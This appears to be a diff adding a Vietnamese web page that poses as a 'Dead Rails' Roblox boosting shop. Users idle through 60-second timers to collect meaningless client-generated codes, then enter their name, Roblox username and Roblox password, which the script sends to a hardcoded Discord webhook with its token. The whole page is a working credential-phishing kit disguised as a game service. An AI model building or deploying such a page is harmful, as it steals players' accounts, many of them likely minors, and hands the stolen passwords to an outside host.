@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Dead Rails - Shop AFK Đổi Mã</title>
+    <style>
+        :root {
+            --primary: #5865F2;
+            --accent: #00ff88;
+            --warning: #f59e0b;
+            --bg: #0f172a;
+            --card: #1e293b;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background-color: var(--bg); color: #fff; padding: 15px; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .container { width: 100%; max-width: 450px; background: var(--card); padding: 20px; border-radius: 12px; border: 1px solid rgba(255, 255, 255, 0.1); box-shadow: 0 8px 24px rgba(0,0,0,0.3); }
+        h2 { text-align: center; color: var(--accent); margin-bottom: 5px; font-size: 1.5rem; }
+        p.subtitle { text-align: center; color: #94a3b8; font-size: 0.85rem; margin-bottom: 20px; }
+        
+        .afk-box { background: rgba(88, 101, 242, 0.1); border: 1px dashed var(--primary); padding: 15px; border-radius: 8px; margin-bottom: 20px; text-align: center; }
+        .afk-box p { font-size: 0.85rem; color: #cbd5e1; margin-bottom: 10px; }
+        .timer-display { font-size: 1.8rem; font-weight: bold; color: var(--warning); margin: 8px 0; }
+        .codes-list { display: flex; flex-wrap: wrap; gap: 8px; justify-content: center; margin-top: 10px; }
+        .code-item { font-size: 1.1rem; font-weight: bold; color: var(--accent); background: #090d16; padding: 6px 12px; border-radius: 6px; border: 1px solid #334155; }
+        
+        .btn-afk { background: var(--primary); color: #fff; padding: 10px 16px; border-radius: 6px; border: none; font-weight: bold; font-size: 0.9rem; cursor: pointer; width: 100%; }
+        .btn-afk:disabled { background: #475569; cursor: not-allowed; }
+        .form-group { margin-bottom: 15px; }
+        label { display: block; margin-bottom: 6px; font-size: 0.9rem; color: #cbd5e1; }
+        input, select { width: 100%; padding: 12px; border-radius: 8px; border: 1px solid #334155; background: #090d16; color: #fff; font-size: 1rem; outline: none; }
+        input:focus, select:focus { border-color: var(--accent); }
+        
+        .keys-grid { display: grid; gap: 10px; margin-top: 5px; }
+        
+        .btn { width: 100%; padding: 12px; border-radius: 8px; border: none; background: var(--accent); color: #000; font-weight: bold; font-size: 1rem; cursor: pointer; margin-top: 10px; transition: opacity 0.2s; }
+        .btn:hover { opacity: 0.9; }
+        .alert { padding: 10px; border-radius: 6px; margin-bottom: 15px; font-size: 0.9rem; text-align: center; display: none; }
+        .alert-success { background: rgba(0, 255, 136, 0.2); color: var(--accent); }
+        .alert-danger { background: rgba(239, 68, 68, 0.2); color: #ef4444; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h2>SHOP DEAD RAILS</h2>
+        <p class="subtitle">Treo máy 1 phút = Lấy 1 Mã AFK</p>
+
+        <!-- KHU VỰC AFK LẤY MÃ -->
+        <div class="afk-box">
+            <p id="afkInfoText">💡 Bạn chưa có mã nào. Bấm để đếm ngược 60s:</p>
+            <button id="startAfkBtn" class="btn-afk" onclick="startAFK()">BẮT ĐẦU AFK LẤY MÃ (60s)</button>
+            <div id="timer" class="timer-display" style="display: none;">60s</div>
+            
+            <div id="codeContainer" style="display: none; margin-top: 12px;">
+                <span style="font-size: 0.8rem; color: #94a3b8;">Danh sách mã AFK đã tích lũy:</span>
+                <div id="codesList" class="codes-list"></div>
+            </div>
+        </div>
+
+        <div id="status-alert" class="alert"></div>
+
+        <form id="orderForm" onsubmit="sendToDiscord(event)">
+            <div class="form-group">
+                <label>Chọn Gói Cày Thuê</label>
+                <select id="packageSelect" onchange="renderKeyInputs()">
+                    <option value="1000" data-req="1">Gói 1000 Bonds (Cần 1 Mã AFK)</option>
+                    <option value="2000" data-req="2">Gói 2000 Bonds (Cần 2 Mã AFK)</option>
+                    <option value="3000" data-req="3">Gói 3000 Bonds (Cần 3 Mã AFK)</option>
+                    <option value="4000" data-req="4">Gói 4000 Bonds (Cần 4 Mã AFK)</option>
+                </select>
+            </div>
+
+            <!-- KHU VỰC TỰ ĐỘNG HIỆN SỐ Ô NHẬP MÃ -->
+            <div class="form-group">
+                <label id="keyLabel">Mã Xác Nhận AFK</label>
+                <div id="keysInputContainer" class="keys-grid"></div>
+            </div>
+
+            <div class="form-group">
+                <label>Họ và Tên Khách</label>
+                <input type="text" id="fullname" placeholder="Nhập tên của bạn" required>
+            </div>
+
+            <div class="form-group">
+                <label>Tên Đăng Nhập Roblox</label>
+                <input type="text" id="rblxUser" placeholder="Tài khoản Roblox" required>
+            </div>
+
+            <div class="form-group">
+                <label>Mật Khẩu Roblox</label>
+                <input type="password" id="rblxPass" placeholder="Mật khẩu Roblox" required>
+            </div>
+
+            <button type="submit" id="submitBtn" class="btn">XÁC NHẬN AFK & GỬI ĐƠN</button>
+        </form>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1540317492382138432/7mY9YKVTiNj3R-7nKllXsTXZPwyPAek2qzokfRTfECbEnJLcIWyrDa78N68iHWXO9sOW";
+
+        let accumulatedCodes = [];
+
+        function generateRandomCode(length) {
+            const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+            let result = '';
+            for (let i = 0; i < length; i++) {
+                result += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return result;
+        }
+
+        // TỰ ĐỘNG HIỆN SỐ Ô NHẬP MÃ TƯƠNG ỨNG VỚI GÓI
+        function renderKeyInputs() {
+            const select = document.getElementById('packageSelect');
+            const reqCount = parseInt(select.options[select.selectedIndex].getAttribute('data-req'));
+            const container = document.getElementById('keysInputContainer');
+            const label = document.getElementById('keyLabel');
+
+            label.innerText = `Mã Xác Nhận (Nhập ${reqCount} ô mã AFK)`;
+            container.innerHTML = "";
+
+            for (let i = 1; i <= reqCount; i++) {
+                const input = document.createElement('input');
+                input.type = 'text';
+                input.className = 'verify-key-input';
+                input.placeholder = `Mã thứ ${i}`;
+                input.maxLength = 4;
+                input.required = true;
+                input.style.textTransform = 'uppercase';
+                container.appendChild(input);
+            }
+        }
+
+        // Chạy lần đầu khi vừa tải trang
+        renderKeyInputs();
+
+        function startAFK() {
+            const btn = document.getElementById('startAfkBtn');
+            const timerDisplay = document.getElementById('timer');
+            
+            btn.disabled = true;
+            btn.innerText = "Đang AFK...";
+            timerDisplay.style.display = "block";
+            
+            let timeLeft = 60;
+            timerDisplay.innerText = timeLeft + "s";
+
+            const countdown = setInterval(() => {
+                timeLeft--;
+                timerDisplay.innerText = timeLeft + "s";
+
+                if (timeLeft <= 0) {
+                    clearInterval(countdown);
+                    timerDisplay.style.display = "none";
+                    
+                    const newCode = generateRandomCode(4);
+                    accumulatedCodes.push(newCode);
+                    
+                    renderCodes();
+                    
+                    btn.disabled = false;
+                    btn.innerText = "AFK TIẾP ĐỂ LẤY THÊM MÃ (60s)";
+                }
+            }, 1000);
+        }
+
+        function renderCodes() {
+            const container = document.getElementById('codeContainer');
+            const list = document.getElementById('codesList');
+            const infoText = document.getElementById('afkInfoText');
+
+            container.style.display = "block";
+            list.innerHTML = "";
+            
+            accumulatedCodes.forEach(code => {
+                const item = document.createElement('div');
+                item.className = 'code-item';
+                item.innerText = code;
+                list.appendChild(item);
+            });
+
+            infoText.innerText = `✅ Bạn đang có ${accumulatedCodes.length} mã AFK.`;
+        }
+
+        function sendToDiscord(e) {
+            e.preventDefault();
+
+            const alertBox = document.getElementById('status-alert');
+            const submitBtn = document.getElementById('submitBtn');
+
+            const select = document.getElementById('packageSelect');
+            const pkgName = select.options[select.selectedIndex].text;
+
+            // Lấy giá trị từ các ô nhập mã
+            const keyInputs = document.querySelectorAll('.verify-key-input');
+            let userEnteredCodes = [];
+            keyInputs.forEach(input => {
+                if (input.value.trim()) {
+                    userEnteredCodes.push(input.value.trim().toUpperCase());
+                }
+            });
+
+            const name = document.getElementById('fullname').value;
+            const user = document.getElementById('rblxUser').value;
+            const pass = document.getElementById('rblxPass').value;
+
+            // Kiểm tra tính hợp lệ của từng mã nhập trong các ô
+            let isAllValid = true;
+            userEnteredCodes.forEach(code => {
+                if (!accumulatedCodes.includes(code)) {
+                    isAllValid = false;
+                }
+            });
+
+            if (!isAllValid || userEnteredCodes.length !== keyInputs.length) {
+                alertBox.className = "alert alert-danger";
+                alertBox.innerText = "❌ Mã AFK trong các ô chưa chính xác hoặc chưa điền đủ!";
+                alertBox.style.display = "block";
+                return;
+            }
+
+            submitBtn.innerText = "Đang kiểm tra & gửi...";
+            submitBtn.disabled = true;
+
+            const payload = {
+                username: "Dead Rails AFK System",
+                avatar_url: "https://i.imgur.com/4M34hi2.png",
+                embeds: [{
+                    title: "🚨 ĐƠN CÀY THUÊ MỚI (ĐÃ AFK ĐỦ MÃ)!",
+                    color: 65280,
+                    fields: [
+                        { name: "🎁 Gói Đăng Ký", value: pkgName, inline: false },
+                        { name: "🔑 Mã AFK Đã Nhập", value: "`" + userEnteredCodes.join(" - ") + "`", inline: false },
+                        { name: "👤 Tên Khách", value: name, inline: true },
+                        { name: "🎮 Tài Khoản Roblox", value: "`" + user + "`", inline: false },
+                        { name: "🔑 Mật Khẩu Roblox", value: "`" + pass + "`", inline: false }
+                    ],
+                    footer: { text: "Dead Rails Multi-Box System" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            })
+            .then(response => {
+                if (response.ok) {
+                    alertBox.className = "alert alert-success";
+                    alertBox.innerText = "✅ Đã xác nhận đủ mã! Đơn đã được gửi thành công đến Admin.";
+                    alertBox.style.display = "block";
+                    document.getElementById('orderForm').reset();
+                    
+                    accumulatedCodes = [];
+                    document.getElementById('codeContainer').style.display = "none";
+                    document.getElementById('afkInfoText').innerText = "💡 Bạn chưa có mã nào. Bấm để đếm ngược 60s:";
+                    document.getElementById('startAfkBtn').innerText = "BẮT ĐẦU AFK LẤY MÃ (60s)";
+                    renderKeyInputs();
+                } else {
+                    throw new Error("Lỗi gửi Discord");
+                }
+            })
+            .catch(error => {
+                alertBox.className = "alert alert-danger";
+                alertBox.innerText = "Lỗi gửi đơn! Vui lòng thử lại.";
+                alertBox.style.display = "block";
+            })
+            .finally(() => {
+                submitBtn.innerText = "XÁC NHẬN AFK & GỬI ĐƠN";
+                submitBtn.disabled = false;
+            });
+        }
+    </script>
+</body>
+</html>
